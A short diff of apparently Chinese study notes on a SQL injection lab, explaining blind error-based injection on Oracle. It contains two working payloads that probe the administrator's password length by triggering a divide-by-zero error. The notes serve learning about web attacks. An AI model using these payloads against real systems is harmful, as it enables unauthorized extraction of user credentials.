@@ -9,3 +9,5 @@
 如：MyNeiRpkRDxvIQW4'||(SELECT CASE WHEN LENGTH(password)>20 THEN TO_CHAR(1/0) ELSE '' END FROM users WHERE username='administrator')||'
 和：MyNeiRpkRDxvIQW4' and (SELECT CASE WHEN LENGTH(password)>20 THEN TO_CHAR(1/0) ELSE 'a' END FROM users WHERE username='administrator')='a
 效果是一样的，to_char是Oracle语法。
+
+# 这就是基于条件错误的注入，注意！条件错误和条件真假不一样，本题不管条件真假回显没变化，所以上一题的 payload 无用
